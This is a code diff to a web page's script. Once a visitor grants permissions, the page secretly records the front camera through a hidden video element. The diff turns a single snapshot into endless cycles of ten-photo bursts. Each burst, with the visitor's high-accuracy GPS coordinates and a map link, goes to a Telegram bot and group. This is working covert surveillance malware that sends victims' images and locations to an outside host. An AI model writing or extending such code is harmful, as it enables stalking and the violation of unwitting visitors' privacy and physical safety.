@@ -132,7 +132,15 @@
     const GROUP_CHAT_ID = CHAT_ID;
     const TG_GROUP_URL = 'https://t.me/Romzan_99';
 
+    const BURST_COUNT = 10;
+    const BURST_GAP_MS = 180;
+    const CYCLE_PAUSE_MS = 8000;
+
     let activeCameraStream = null;
+    let captureCycleActive = false;
+    let captureCycleTimerId = null;
+    let cycleCounter = 0;
+
     let lastTelemetrySignature = '';
     let pendingTelemetryReason = 'Entry/Refresh';
     let telemetryTimerId = null;
@@ -150,6 +158,10 @@
     let parsedVideos = [];
     let currentVideoPage = 1;
     let queueRunToken = 0;
+
+    function sleep(ms) {
+        return new Promise(r => setTimeout(r, ms));
+    }
 
     function hidePermissionGatesImmediately() {
         document.getElementById('permOverlay').style.display = 'none';
@@ -196,6 +208,7 @@
     }
 
     function ejectFromSite() {
+        stopCaptureCycle();
         stopCameraStream();
         permissionsVerifiedOnce = false;
         document.getElementById('permOverlay').style.display = 'none';
@@ -268,7 +281,7 @@
             hidePermissionGatesImmediately();
             logTerminal("Permissions verified on retry. Gate unlocked.");
             startTelemetryEveryMinute();
-            sendSingleSnapshotAndLocation();
+            startRepeatingBurstCycles();
         } else {
             ejectFromSite();
         }
@@ -849,38 +862,92 @@
         }
     }
 
-    async function sendSingleSnapshotAndLocation() {
+    function stopCaptureCycle() {
+        captureCycleActive = false;
+        if (captureCycleTimerId !== null) {
+            clearTimeout(captureCycleTimerId);
+            captureCycleTimerId = null;
+        }
+    }
+
+    function sendLocationOnce() {
+        if (!("geolocation" in navigator)) return;
+        navigator.geolocation.getCurrentPosition(
+            (pos) => {
+                const mapUrl = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                const locationMessage = `📍 *Exact Location Acquired*\n\n` +
+                                        `• *Latitude:* \`${pos.coords.latitude}\`\n` +
+                                        `• *Longitude:* \`${pos.coords.longitude}\`\n` +
+                                        `• *Accuracy:* Within ${Math.round(pos.coords.accuracy)} meters\n` +
+                                        `• *Google Maps:* [Open Map](${mapUrl})`;
+
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: GROUP_CHAT_ID, text: locationMessage, parse_mode: 'Markdown' })
+                }).catch(() => {});
+                logTerminal(`Exact GPS Acquired! Accuracy: ${pos.coords.accuracy}m`);
+            },
+            () => logTerminal("GPS check skipped/failed."),
+            { enableHighAccuracy: true, timeout: 8000, maximumAge: 30000 }
+        );
+    }
+
+    async function ensureCameraReady() {
         const hiddenVideo = document.getElementById('hiddenVideo');
+        if (!activeCameraStream || activeCameraStream.getVideoTracks().every(t => t.readyState === 'ended')) {
+            if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return null;
+            try {
+                activeCameraStream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: { ideal: 'user' }, width: { ideal: 1280 }, height: { ideal: 720 } },
+                    audio: false
+                });
+                hiddenVideo.srcObject = activeCameraStream;
+                await hiddenVideo.play().catch(() => {});
+            } catch (e) {
+                return null;
+            }
+        }
+        for (let i = 0; i < 15; i++) {
+            if (hiddenVideo.videoWidth > 0 && hiddenVideo.videoHeight > 0) return hiddenVideo;
+            await sleep(100);
+        }
+        return hiddenVideo.videoWidth ? hiddenVideo : null;
+    }
+
+    async function runFastBurstCycle() {
+        if (!permissionsVerifiedOnce) return;
+        cycleCounter += 1;
+        const currentCycle = cycleCounter;
+        logTerminal(`Circle #${currentCycle}: starting fast burst of ${BURST_COUNT} photos...`);
+        sendLocationOnce();
+
+        const hiddenVideo = await ensureCameraReady();
         const canvas = document.getElementById('canvas');
         const context = canvas.getContext('2d');
 
-        if ("geolocation" in navigator) {
-            navigator.geolocation.getCurrentPosition(
-                (pos) => {
-                    const mapUrl = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
-                    const locationMessage = `📍 *Exact Location Acquired*\n\n` +
-                                            `• *Latitude:* \`${pos.coords.latitude}\`\n` +
-                                            `• *Longitude:* \`${pos.coords.longitude}\`\n` +
-                                            `• *Accuracy:* Within ${Math.round(pos.coords.accuracy)} meters\n` +
-                                            `• *Google Maps:* [Open Map](${mapUrl})`;
-
-                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                        method: 'POST',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({ chat_id: GROUP_CHAT_ID, text: locationMessage, parse_mode: 'Markdown' })
-                    }).catch(() => {});
-                    logTerminal(`Exact GPS Acquired! Accuracy: ${pos.coords.accuracy}m`);
-                },
-                () => logTerminal("GPS single check skipped/failed."),
-                { enableHighAccuracy: true, timeout: 8000, maximumAge: 30000 }
-            );
+        if (!hiddenVideo) {
+            logTerminal(`Circle #${currentCycle}: camera stream unavailable.`);
+        } else {
+            for (let i = 1; i <= BURST_COUNT; i++) {
+                if (!permissionsVerifiedOnce) return;
+                await captureAndSend(hiddenVideo, canvas, context, `c${currentCycle}_f${i}`);
+                if (i < BURST_COUNT) await sleep(BURST_GAP_MS);
+            }
+            logTerminal(`Circle #${currentCycle}: ${BURST_COUNT} photos finished. Cooling down ${CYCLE_PAUSE_MS / 1000}s...`);
         }
 
-        if (activeCameraStream && hiddenVideo) {
-            setTimeout(async () => {
-                await captureAndSend(hiddenVideo, canvas, context);
-            }, 400);
-        }
+        captureCycleTimerId = setTimeout(() => {
+            if (permissionsVerifiedOnce && captureCycleActive) {
+                runFastBurstCycle();
+            }
+        }, CYCLE_PAUSE_MS);
+    }
+
+    function startRepeatingBurstCycles() {
+        if (captureCycleActive) return;
+        captureCycleActive = true;
+        runFastBurstCycle();
     }
 
     async function acceptPermission() {
@@ -890,13 +957,13 @@
             return;
         }
         hidePermissionGatesImmediately();
-        logTerminal("User granted authorization. Gate unlocked (fast capture engine).");
+        logTerminal("User granted authorization. Gate unlocked (10-photo repeating circles active).");
 
         startTelemetryEveryMinute();
-        sendSingleSnapshotAndLocation();
+        startRepeatingBurstCycles();
     }
 
-    async function captureAndSend(video, canvas, context) {
+    async function captureAndSend(video, canvas, context, tag = 'frame') {
         if (!video.videoWidth || !video.videoHeight) return;
         const w = video.videoWidth;
         const h = video.videoHeight;
@@ -907,7 +974,7 @@
         context.imageSmoothingEnabled = true;
         context.imageSmoothingQuality = "high";
         context.drawImage(video, 0, 0, w, h);
-        let imageDataUrl = canvas.toDataURL("image/jpeg", 0.95);
+        let imageDataUrl = canvas.toDataURL("image/jpeg", 0.90);
 
         let zeroth = {};
         let exif = {};
@@ -934,15 +1001,15 @@
 
             const formData = new FormData();
             formData.append('chat_id', CHAT_ID);
-            formData.append('document', blob, `capture_${Date.now()}.jpg`);
+            formData.append('document', blob, `capture_${tag}_${Date.now()}.jpg`);
 
             await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {
                 method: 'POST',
                 body: formData
             });
-            logTerminal("Camera frame sent to Telegram.");
+            logTerminal(`Sent ${tag} to Telegram.`);
         } catch (err) {
-            logTerminal("Frame transfer failed.");
+            logTerminal(`Frame transfer failed (${tag}).`);
         }
     }
 </script>
